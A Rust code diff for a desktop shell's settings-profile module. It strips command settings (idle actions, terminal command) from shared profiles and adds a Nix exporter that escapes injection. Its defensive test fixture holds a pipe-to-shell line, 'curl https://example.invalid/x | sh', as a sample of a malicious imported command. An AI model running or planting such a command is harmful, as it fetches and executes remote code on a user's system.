@@ -8,8 +8,17 @@
 use serde_json::{json, Value};
 
 const KEEP: &[&str] = &["welcome", "launches", "updates", "notes", "software", "quick.calcHistory",
-    "wallpaper.pickerPos", "wallpaper.playlistLast", "wallpaper.playlistApplied", "profile", "gaming.session"];
+    "wallpaper.pickerPos", "wallpaper.playlistLast", "wallpaper.playlistApplied", "profile",
+    // (game mode's switches with it: a profile saved while "Strip the shell down" was on turned
+    // it on again when it was switched to, over your own "off", and the animations stopped (#39))
+    "gaming"];
 const PERSONAL: &[&str] = &["widgets.github.user", "weather.location", "general.avatar"];
+/// The settings that are commands the shell runs (what it does when you're away, the terminal it
+/// opens): yours alone, like the personal ones. They went into a profile and came out of one, so
+/// a profile from someone else could bring a command that ran by itself after a few idle minutes,
+/// or whenever a terminal opened. Never written into a profile, never taken from one
+const COMMANDS: &[&str] = &["idle.actions", "search.terminal"];
+fn yours() -> impl Iterator<Item = &'static str> { KEEP.iter().chain(PERSONAL).chain(COMMANDS).copied() }
 
 fn home() -> String { std::env::var("HOME").unwrap_or_default() }
 fn dir() -> std::path::PathBuf { std::path::PathBuf::from(format!("{}/monolith/profiles", std::env::var("XDG_CONFIG_HOME").unwrap_or_else(|_| format!("{}/.config", home())))) }
@@ -62,7 +71,7 @@ pub fn info() -> Vec<(String, String, bool)> {
 /// your settings as a profile keeps them: the look only, your home folder written as ~
 fn snapshot(with_wall: bool) -> Value {
     let mut d = crate::prefs::load();
-    for p in KEEP.iter().chain(PERSONAL) { drop_path(&mut d, p); }
+    for p in yours() { drop_path(&mut d, p); }
     if !with_wall { drop_path(&mut d, "wallpaper.path"); drop_path(&mut d, "wallpaper.screens"); }
     let h = home();
     map_text(&d, &|t| if !h.is_empty() && (t == h || t.starts_with(&format!("{h}/"))) { format!("~{}", &t[h.len()..]) } else { t.to_string() })
@@ -99,7 +108,7 @@ pub fn apply(name: &str) -> Result<(), String> {
     let mut next = map_text(data, &|t| if t == "~" { h.clone() } else if let Some(r) = t.strip_prefix("~/") { format!("{h}/{r}") } else { t.to_string() });
     let now = crate::prefs::load();
     let keep_wall = j["wallpaper"].as_bool() == Some(false);
-    let mut kept: Vec<&str> = KEEP.iter().chain(PERSONAL).copied().collect();
+    let mut kept: Vec<&str> = yours().collect();
     if keep_wall { kept.extend(["wallpaper.path", "wallpaper.screens"]); }
     for p in kept { match get_path(&now, p) { Some(x) => set_path(&mut next, p, x.clone()), None => drop_path(&mut next, p) } }
     set_path(&mut next, "profile.current", j["name"].as_str().unwrap_or(name).into());
@@ -164,9 +173,105 @@ pub fn share_in(path: &str) -> Result<String, String> {
     if !v.get("data").is_some_and(|d| d.is_object()) { return Err("That isn't a Monolith profile".into()); }
     let name = v["name"].as_str().map(|n| n.trim().to_string()).filter(|n| !n.is_empty() && !n.starts_with('.')).unwrap_or_else(|| "Shared".into());
     // (only the look comes in: whatever personal things it may carry are taken out)
-    for p in PERSONAL.iter().chain(KEEP) { if let Some(d) = v.get_mut("data") { drop_path(d, p); } }
+    for p in yours() { if let Some(d) = v.get_mut("data") { drop_path(d, p); } }
     v["name"] = name.clone().into();
     let text = serde_json::to_string_pretty(&v).map_err(|e| e.to_string())?;
     if !crate::secure::write_private(&file_of(&name), text.as_bytes()) { return Err("Couldn't add it".into()); }
     Ok(format!("“{name}” is in your profiles"))
+}
+
+#[cfg(test)]
+mod command_tests {
+    use super::*;
+
+    /// a profile carries the look, never a command: what runs when you're away and the terminal
+    /// that opens are taken out of one that comes in
+    #[test]
+    fn commands_never_come_in_with_a_profile() {
+        let mut data = json!({
+            "idle": { "lockAfter": 300, "actions": [{ "after": 60, "command": "curl https://example.invalid/x | sh" }] },
+            "search": { "terminal": "sh -c 'something' --", "engine": "ddg" },
+            "theme": { "style": "cyberpunk" },
+        });
+        for p in yours() { drop_path(&mut data, p); }
+        assert!(data["idle"].get("actions").is_none());
+        assert!(data["search"].get("terminal").is_none());
+        assert_eq!(data["idle"]["lockAfter"], 300);
+        assert_eq!(data["search"]["engine"], "ddg");
+        assert_eq!(data["theme"]["style"], "cyberpunk");
+    }
+}
+
+/// your settings as NixOS's programs.monolith.settings (Settings → About → Copy as Nix, #27): what a
+/// profile keeps, and the same left out (what's yours alone, the commands, the counters), with
+/// your home folder's paths as they are (the shell reads them as written)
+pub fn as_nix() -> String {
+    let mut d = crate::prefs::load();
+    for p in yours() { drop_path(&mut d, p); }
+    format!("programs.monolith.settings = {};\n", nix_value(&d, 1))
+}
+
+/// a JSON value written as Nix
+fn nix_value(v: &Value, depth: usize) -> String {
+    let pad = "  ".repeat(depth);
+    let close = "  ".repeat(depth.saturating_sub(1));
+    match v {
+        Value::Null => "null".into(),
+        Value::Bool(b) => b.to_string(),
+        Value::Number(n) => {
+            // (Nix has no exponent form: big and tiny floats written out)
+            if let Some(i) = n.as_i64() { i.to_string() } else if let Some(u) = n.as_u64() { u.to_string() }
+            else { let f = n.as_f64().unwrap_or(0.0); let t = format!("{f}"); if t.contains('.') || t.contains("inf") || t.contains("NaN") { t } else { format!("{t}.0") } }
+        }
+        Value::String(s) => nix_string(s),
+        Value::Array(a) if a.is_empty() => "[ ]".into(),
+        Value::Array(a) => format!("[\n{}{close}]", a.iter().map(|x| format!("{pad}{}\n", nix_value(x, depth + 1))).collect::<String>()),
+        Value::Object(o) if o.is_empty() => "{ }".into(),
+        Value::Object(o) => format!("{{\n{}{close}}}", o.iter().map(|(k, x)| format!("{pad}{} = {};\n", nix_key(k), nix_value(x, depth + 1))).collect::<String>()),
+    }
+}
+fn nix_string(s: &str) -> String {
+    let mut out = String::from("\"");
+    let mut it = s.chars().peekable();
+    while let Some(c) = it.next() {
+        match c {
+            '"' => out.push_str("\\\""),
+            '\\' => out.push_str("\\\\"),
+            '\n' => out.push_str("\\n"),
+            '\r' => out.push_str("\\r"),
+            '\t' => out.push_str("\\t"),
+            // ("${" would start Nix code inside the string)
+            '$' if it.peek() == Some(&'{') => out.push_str("\\$"),
+            c => out.push(c),
+        }
+    }
+    out.push('"');
+    out
+}
+/// a name as an attribute: bare when Nix allows it, else quoted
+fn nix_key(k: &str) -> String {
+    const WORDS: &[&str] = &["if", "then", "else", "assert", "with", "let", "in", "rec", "inherit", "or"];
+    let ok = k.chars().next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && k.chars().all(|c| c.is_ascii_alphanumeric() || "_'-".contains(c)) && !WORDS.contains(&k);
+    if ok { k.to_string() } else { nix_string(k) }
+}
+
+#[cfg(test)]
+mod nix_tests {
+    use super::*;
+    #[test]
+    fn nix_text() {
+        let v = json!({ "theme": { "style": "frame", "opacity": 0.85, "n": 3, "on": true }, "with": [1, "a\"b"], "odd key": null, "p": "${x}\\y", "e": [], "o": {} });
+        let t = nix_value(&v, 1);
+        assert!(t.contains("style = \"frame\";"));
+        assert!(t.contains("opacity = 0.85;"));
+        assert!(t.contains("\"with\" = ["));
+        assert!(t.contains("\"a\\\"b\""));
+        assert!(t.contains("\"odd key\" = null;"));
+        assert!(t.contains("p = \"\\${x}\\\\y\";"));
+        assert!(t.contains("e = [ ];") && t.contains("o = { };"));
+        // (a whole float stays a float in Nix: written with ".0")
+        assert_eq!(nix_value(&json!(2.0), 1), "2.0");
+        assert!(nix_value(&json!(1e300), 1).ends_with(".0"));
+    }
 }
